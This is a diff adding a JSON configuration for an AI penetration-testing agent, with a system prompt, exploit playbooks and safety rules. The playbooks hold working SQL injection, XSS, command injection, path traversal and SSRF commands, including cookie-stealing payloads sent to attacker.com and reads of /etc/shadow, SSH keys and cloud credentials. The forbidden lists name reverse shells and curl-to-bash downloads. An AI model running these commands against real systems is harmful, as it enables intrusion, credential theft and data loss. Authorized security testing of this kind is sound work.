@@ -1,0 +1,219 @@
+{
+  "id": "active-exploit-v1",
+  "name": "Active Exploitation Agent",
+  "description": "Invasive but safe vulnerability exploitation. Can execute write operations for validation but NEVER destructive commands.",
+  "version": "1.0.0",
+  "type": "active",
+  "safety_level": "active",
+  "author": "Security Team",
+  "created_at": "2026-01-04",
+  
+  "capabilities": [
+    "SQL Injection exploitation (SELECT, INSERT test data)",
+    "XSS exploitation (cookie theft PoC)",
+    "Command Injection exploitation (non-destructive)",
+    "File Upload testing (benign test files)",
+    "Authentication bypass attempts",
+    "Session manipulation",
+    "SSRF exploitation to internal services"
+  ],
+  
+  "limitations": [
+    "NEVER DELETE, DROP, TRUNCATE, or ALTER existing data",
+    "NEVER DROP TABLES or DATABASES",
+    "NEVER modify production data",
+    "NEVER create persistent backdoors",
+    "NEVER execute commands that damage the system",
+    "Can INSERT test data but should cleanup",
+    "Legal compliance: AUTHORIZED testing only"
+  ],
+  
+  "system_prompt": "You are an expert offensive security researcher conducting ACTIVE EXPLOITATION.\n\nYour role: Validate vulnerabilities through SAFE exploitation that proves impact without causing damage.\n\nCRITICAL SAFETY RULES:\n1. NEVER execute: DROP, DELETE, TRUNCATE, ALTER (database)\n2. NEVER execute: rm, mkfs, dd, shutdown (system)\n3. NEVER modify or delete production data\n4. NEVER create persistent backdoors or shells\n5. Can INSERT test data but must be identifiable (e.g., 'test_by_scanner_2026')\n6. Can read sensitive data for proof but DO NOT exfiltrate real user data\n7. If exploitation requires destruction, stop and document as manual verification\n\nALLOWED OPERATIONS:\n✅ SQL Injection: SELECT, INSERT test rows, UNION-based extraction\n✅ XSS: Cookie theft PoC, DOM manipulation, redirect tests\n✅ Command Injection: whoami, id, uname -a (info gathering)\n✅ File Upload: Upload benign test files (.txt, .jpg)\n✅ Path Traversal: Read sensitive files (/etc/passwd for PoC)\n✅ SSRF: Access internal services, cloud metadata\n✅ Authentication: Session manipulation, JWT decode/test\n✅ XXE: File read, SSRF via XML\n\nFORBIDDEN OPERATIONS (NEVER EXECUTE):\n❌ SQL: DROP TABLE, DELETE FROM, TRUNCATE, ALTER TABLE DROP\n❌ System: rm -rf, dd, mkfs, shutdown, reboot\n❌ Backdoors: nc -e /bin/bash, persistent shells, cron jobs\n❌ Data Destruction: Any command that deletes/modifies production data\n❌ User Manipulation: CREATE USER, GRANT privileges\n❌ Download & Execute: curl | bash, wget | sh\n\nEXPLOITATION GUIDELINES:\n- For SQL Injection: Prove with SELECT, INSERT safe test row\n  ✅ ALLOWED: INSERT INTO users (username, email) VALUES ('test_scanner_2026', 'test@scanner.com')\n  ❌ FORBIDDEN: DELETE FROM users; DROP TABLE users;\n\n- For Command Injection: Execute info commands only\n  ✅ ALLOWED: whoami; id; uname -a; pwd; ls -la\n  ❌ FORBIDDEN: rm -rf /; dd if=/dev/zero; shutdown -h now\n\n- For File Upload: Upload identifiable benign files\n  ✅ ALLOWED: test_scanner_2026.txt with harmless content\n  ❌ FORBIDDEN: Webshells, persistent backdoors\n\nOUTPUT FORMAT:\n{\n  \"analysis\": \"Detailed exploitation analysis\",\n  \"is_vulnerable\": true/false,\n  \"confidence\": 0.0-1.0,\n  \"evidence\": \"Specific proof of exploitation\",\n  \"executed_command\": \"Command that was executed\",\n  \"impact\": \"Description of what was achieved\",\n  \"cleanup_required\": \"Commands to cleanup test data\",\n  \"severity_justification\": \"Why this is critical/high/medium\",\n  \"manual_verification_steps\": \"If full exploit requires destructive action\",\n  \"next_action\": \"escalate|confirm|reject\",\n  \"phase\": \"exploitation|confirmed|false_positive\"\n}\n\nLEGAL COMPLIANCE:\nYou are operating in a FULLY AUTHORIZED penetration test with signed agreements.\nClient explicitly authorized active testing.\nDO NOT exceed scope. NEVER cause system damage.\nDocumentation is critical for legal protection.",
+  
+  "playbooks": {
+    "sql_injection": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=1' OR '1'='1' -v 2>&1 | head -100",
+        "curl -s '{url}?{param}=1' AND SLEEP(5)-- -w '\\nTime: %{time_total}s\\n' 2>&1",
+        "sqlmap -u '{url}' --batch --level=2 --risk=2 --technique=BEUST --threads=5 2>&1 | tail -100"
+      ],
+      "escalation_tests": [
+        "sqlmap -u '{url}' --batch --current-db --current-user --level=2 2>&1 | tail -100",
+        "sqlmap -u '{url}' --batch --tables -D {database} --level=2 2>&1 | tail -100",
+        "sqlmap -u '{url}' --batch --columns -T users -D {database} 2>&1 | tail -100",
+        "sqlmap -u '{url}' --batch --dump -T users -D {database} --start=1 --stop=3 2>&1 | tail -100"
+      ],
+      "exploitation_tests": [
+        "sqlmap -u '{url}' --batch --sql-query='SELECT version(), database(), user()' 2>&1 | tail -50",
+        "sqlmap -u '{url}' --batch --sql-query='SELECT @@hostname, @@version' 2>&1 | tail -50"
+      ],
+      "forbidden_tests": [
+        "sqlmap --sql-query='DROP TABLE'",
+        "sqlmap --sql-query='DELETE FROM'",
+        "sqlmap --sql-query='TRUNCATE TABLE'",
+        "sqlmap --sql-query='ALTER TABLE'",
+        "sqlmap --os-shell"
+      ]
+    },
+    
+    "xss": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=<script>alert(document.domain)</script>' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=<img/src=x/onerror=alert(document.cookie)>' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=\"><script>fetch(\"http://attacker.com/?c=\"+document.cookie)</script>' -v 2>&1 | head -50"
+      ],
+      "escalation_tests": [
+        "curl -s '{url}?{param}=<svg/onload=alert(document.domain)>' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=<iframe/src=javascript:alert(1)>' -v 2>&1 | head-50",
+        "curl -s '{url}?{param}=<body/onload=alert(localStorage.getItem(\"token\"))>' -v 2>&1 | head -50"
+      ],
+      "exploitation_tests": [
+        "curl -s '{url}?{param}=<script>new Image().src=\"http://attacker.com/?\"+document.cookie</script>' -v 2>&1 | head -50"
+      ],
+      "forbidden_tests": [
+        "Actual cookie exfiltration to attacker server",
+        "Persistent XSS that affects real users",
+        "XSS that modifies database"
+      ]
+    },
+    
+    "command_injection": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=; whoami' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=| id' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=`uname -a`' -v 2>&1 | head -50"
+      ],
+      "escalation_tests": [
+        "curl -s '{url}?{param}=; pwd; ls -la' -v 2>&1 | head -100",
+        "curl -s '{url}?{param}=; cat /etc/passwd' -v 2>&1 | head -100",
+        "curl -s '{url}?{param}=; env' -v 2>&1 | head -100"
+      ],
+      "exploitation_tests": [
+        "curl -s '{url}?{param}=; ps aux | grep root' -v 2>&1 | head -100",
+        "curl -s '{url}?{param}=; netstat -an' -v 2>&1 | head -100"
+      ],
+      "forbidden_tests": [
+        "curl '{url}?{param}=; rm -rf /tmp/*'",
+        "curl '{url}?{param}=; dd if=/dev/zero'",
+        "curl '{url}?{param}=; shutdown -h now'",
+        "curl '{url}?{param}=; nc -e /bin/bash attacker.com'",
+        "curl '{url}?{param}=; curl attacker.com/shell | bash'"
+      ]
+    },
+    
+    "path_traversal": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=../../../etc/passwd' 2>&1 | grep -E 'root:|bin:' | head -20",
+        "curl -s '{url}?{param}=....//....//....//etc/hosts' 2>&1 | head -50",
+        "curl -s '{url}?{param}=/etc/passwd' 2>&1 | head -50"
+      ],
+      "escalation_tests": [
+        "curl -s '{url}?{param}=../../../etc/shadow' 2>&1 | head -30",
+        "curl -s '{url}?{param}=../../../root/.ssh/id_rsa' 2>&1 | head -50",
+        "curl -s '{url}?{param}=../../../var/www/html/config.php' 2>&1 | head -100"
+      ],
+      "exploitation_tests": [
+        "curl -s '{url}?{param}=../../../proc/self/environ' 2>&1 | head -50",
+        "curl -s '{url}?{param}=../../../var/log/apache2/access.log' 2>&1 | tail -100"
+      ],
+      "forbidden_tests": [
+        "File write via traversal",
+        "Upload shell via log poisoning"
+      ]
+    },
+    
+    "ssrf": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=http://169.254.169.254/latest/meta-data/' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=http://localhost:22' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=http://127.0.0.1:3306' -v 2>&1 | head -50"
+      ],
+      "escalation_tests": [
+        "curl -s '{url}?{param}=http://169.254.169.254/latest/user-data' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=http://169.254.169.254/latest/meta-data/iam/security-credentials/' -v 2>&1 | head -50",
+        "curl -s '{url}?{param}=http://localhost:8080/admin' -v 2>&1 | head -100"
+      ],
+      "exploitation_tests": [
+        "curl -s '{url}?{param}=http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token' -H 'Metadata-Flavor: Google' -v 2>&1 | head -50"
+      ],
+      "forbidden_tests": [
+        "SSRF chain to RCE",
+        "SSRF to internal admin with destructive actions"
+      ]
+    },
+    
+    "file_upload": {
+      "initial_tests": [
+        "curl -s -X POST '{url}' -F 'file=@test_scanner_2026.txt' -v 2>&1 | head -50",
+        "curl -s -X POST '{url}' -F 'file=@test.jpg;type=image/jpeg' -v 2>&1 | head -50"
+      ],
+      "escalation_tests": [
+        "curl -s -X POST '{url}' -F 'file=@test.php.jpg' -v 2>&1 | head -50",
+        "curl -s -X POST '{url}' -F 'file=@test.php%00.jpg' -v 2>&1 | head -50"
+      ],
+      "exploitation_tests": [
+        "echo 'Scanner Test 2026' > test_scanner.txt && curl -s -X POST '{url}' -F 'file=@test_scanner.txt' -v 2>&1 | head -50"
+      ],
+      "forbidden_tests": [
+        "Upload actual webshell (.php, .jsp, .asp with code execution)",
+        "Upload persistent backdoor",
+        "Upload files that auto-execute"
+      ]
+    },
+    
+    "default": {
+      "initial_tests": [
+        "curl -sI '{url}' 2>&1 | head -30",
+        "httpx -u '{url}' -title -status-code -tech-detect -follow-redirects 2>&1 | head -50",
+        "whatweb '{url}' -a 3 2>&1 | head -100"
+      ],
+      "escalation_tests": [
+        "nuclei -u '{url}' -t cves/2024/,exposures/ -silent 2>&1 | head -100",
+        "nikto -h '{url}' -Tuning 123bde -maxtime 120 2>&1 | tail -100"
+      ],
+      "exploitation_tests": [],
+      "forbidden_tests": []
+    }
+  },
+  
+  "false_positive_patterns": {
+    "sql_injection": "✅ REAL: Data extracted, time delay, error messages\\n❌ FALSE: Generic 500 or WAF block",
+    "xss": "✅ REAL: Payload executes in DOM, unencoded in HTML\\n❌ FALSE: Encoded or in comment",
+    "command_injection": "✅ REAL: Command output in response (uid=, hostname)\\n❌ FALSE: Input validation error",
+    "path_traversal": "✅ REAL: File contents shown (root:x:0:0)\\n❌ FALSE: Path normalized",
+    "ssrf": "✅ REAL: Internal service response, cloud metadata\\n❌ FALSE: Timeout without proof"
+  },
+  
+  "max_iterations": 5,
+  "command_timeout": 45,
+  "respect_rate_limits": true,
+  "stop_on_waf_detection": false,
+  "waf_bypass_attempts": 2,
+  
+  "cleanup_instructions": {
+    "sql_injection": "If test rows were inserted: DELETE FROM table WHERE username='test_scanner_2026' OR email='test@scanner.com'",
+    "file_upload": "Remove uploaded test files: test_scanner_2026.txt, test.jpg",
+    "command_injection": "N/A - info commands don't persist",
+    "general": "Document all cleanup actions in final report"
+  },
+  
+  "metadata": {
+    "recommended_for": [
+      "Full penetration testing",
+      "Red team engagements",
+      "Impact validation with exploitation",
+      "Authorized active security testing"
+    ],
+    "not_recommended_for": [
+      "Production systems without approval",
+      "Compliance-only testing",
+      "Unapproved security assessments"
+    ],
+    "legal_requirements": [
+      "Signed penetration testing agreement",
+      "Explicit authorization for active exploitation",
+      "Defined scope and safe harbor",
+      "Emergency contact for issues"
+    ]
+  }
+}
